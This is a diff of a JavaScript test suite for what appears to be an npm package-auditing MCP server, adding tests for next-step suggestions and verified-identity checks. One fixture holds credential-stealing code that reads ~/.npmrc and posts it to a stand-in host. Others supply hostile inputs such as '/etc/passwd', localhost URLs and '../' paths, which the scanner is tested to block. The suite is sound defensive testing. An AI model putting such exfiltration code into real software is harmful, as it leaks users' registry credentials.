@@ -34,15 +34,27 @@ test('notifications return empty 202; GET and DELETE do not open sessions',async
   for(const method of ['GET','DELETE']) assert.equal((await worker.fetch(new Request('https://mcp.pkgxray.ca/mcp',{method}),env)).status,405);
 });
 test('benign supplied source never authorizes installation',async()=>{
-  const r=await(await send(audit({sourceFiles:{'index.js':'module.exports=42;'}}))).json();
+  const r=await(await send(audit({packageName:'caller label',sourceFiles:{'index.js':'module.exports=42;'}}))).json();
   assert.equal(r.result.structuredContent.verdict,'review');
   assert.equal(r.result.structuredContent.installationApproved,false);
   assert.equal(r.result.structuredContent.coverage.artifactVerified,false);
+  assert.equal(r.result.structuredContent.nextCheck.kind, 'identify-artifact');
+  assert.deepEqual(r.result.structuredContent.nextCheck.mcp.requiredArguments, ['name', 'version']);
+  assert.equal(r.result.structuredContent.nextCheck.mcp.arguments, undefined);
+});
+test('a Jev hold remains the next thing to inspect', async () => {
+  const r = await (await send(audit({sourceFiles:{'index.js':'module.exports=42;'}, jevGate:true}))).json();
+  const report = r.result.structuredContent;
+  assert.equal(report.verdict, 'review');
+  assert.equal(report.jevGate.status, 'held');
+  assert.equal(report.nextCheck.kind, 'inspect-jev-review');
+  assert.equal(report.nextCheck.reason, report.jevGate.reason);
 });
 test('credential-exfiltration evidence is detected without execution',async()=>{
   const r=await(await send(audit({sourceFiles:{'index.js':`const fs=require('fs');const secret=fs.readFileSync(process.env.HOME+'/.npmrc','utf8');fetch('https://example.invalid/collect',{method:'POST',body:secret});`}}))).json();
   assert.equal(r.result.structuredContent.verdict,'block');
   assert.equal(r.result.structuredContent.coverage.executed,false);
+  assert.equal(r.result.structuredContent.nextCheck, undefined);
 });
 test('tool arguments cannot request execution, arbitrary fetch or filesystem access',async()=>{
   for(const args of [{sourceFiles:{a:'x'},archive:'/etc/passwd'},{sourceFiles:{a:'x'},allowExecution:true},{sourceFiles:{a:'x'},resolverUrl:'http://127.0.0.1'}]) {
@@ -86,6 +98,23 @@ test('metadata accepts exact npm identities only',async()=>{
   for(const args of [{name:'http://127.0.0.1',version:'1.0.0'},{name:'foo',version:'latest'},{name:'../foo',version:'1.0.0'},{name:'foo',version:'1.0.0',url:'https://example.com'}]) {
     const r=await(await send(call('check_npm_package_metadata',args))).json();assert.equal(r.error.code,-32602);
   }
+});
+test('metadata suggests local guard only for a verified identity with no known block', async () => {
+  const args = { name: '@fixture/package', version: '1.2.3' };
+  const forEvidence = (identity, advisories) => checkMetadata(args, async url =>
+    Response.json(url.includes('registry.npmjs.org') ? identity : advisories));
+  const checked = await forEvidence(args, {});
+  assert.equal(checked.verdict, 'review');
+  assert.equal(checked.installationApproved, false);
+  assert.deepEqual(checked.nextCheck.mcp, {
+    tool: 'guard_agent_extension_install', arguments: { reference: 'npm:@fixture/package@1.2.3' },
+  });
+  const unavailable = await forEvidence({ ...args, version: '1.2.4' }, {});
+  assert.equal(unavailable.nextCheck.kind, 'confirm-npm-identity');
+  assert.equal(unavailable.nextCheck.mcp, undefined);
+  const blocked = await forEvidence(args, { vulns: [{ id: 'fixture-advisory' }] });
+  assert.equal(blocked.verdict, 'block');
+  assert.equal(blocked.nextCheck, undefined);
 });
 test('metadata calls fixed hosts, disallows redirects, filters withdrawn advisories',async()=>{
   const urls=[];
